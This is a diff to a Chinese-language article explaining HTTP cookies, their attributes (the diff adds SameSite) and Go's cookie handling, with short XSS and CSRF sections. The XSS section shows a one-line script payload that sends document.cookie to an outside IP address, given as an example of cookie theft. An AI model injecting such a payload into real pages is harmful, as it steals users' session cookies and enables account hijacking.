@@ -2,7 +2,7 @@
 
 HTTP Cookie（也叫Web Cookie或浏览器Cookie）是服务器发送到用户浏览器并保存在本地的一小块数据，它会在浏览器下次向同一服务器再发起请求时被携带并发送到服务器上。通常，它用于告知服务端两个请求是否来自同一浏览器，如保持用户的登录状态。Cookie使基于无状态的HTTP协议记录稳定的状态信息成为了可能。
 
-**cookie的本质就是http的cookie Header里面写的数据**
+**cookie的本质就是http的请求Header `Cookie`里面的键值数据**
 
 例如访问[官网](https://golang.org)，chrome78网络请求里面的活动请求header，在cookie header第一段数据就是__utmc=110886291,就是一个cookie的键值数据。
 
@@ -36,6 +36,7 @@ user-agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML,
 |  过期时间 |  Expire |  失效时间 |
 |  是否安全 |  Secure |  是否只能用于https |
 |  是否仅用于http |  HttpOnly |  是否仅用于http传输 true时阅览器document无法读取 |
+| SameSite  | SameSite | 该属性决定在跨域时是否自动发送这个cookie，csrf防范的一种 |
 
 ## http
 
@@ -177,13 +178,13 @@ func (r *Request) AddCookie(c *Cookie) {
 
 ### XSS
 
-XSS触发后盗取cookie信息，然后使用Cookie信息操作。
+[XSS](http security#xss)触发后盗取cookie信息，然后使用Cookie信息操作。
 
 `<script>window.open('http://10.65.20.196:8080/cookie.asp?msg='+document.cookie)</script>`
 
 ### CSRF
 
-cookie是CSRF两种基本触发条件之一。
+cookie是[CSRF](http csrf)两种基本触发条件之一。
 
 [1]: https://tools.ietf.org/html/rfc6265
 [2]: https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Headers/Cookie
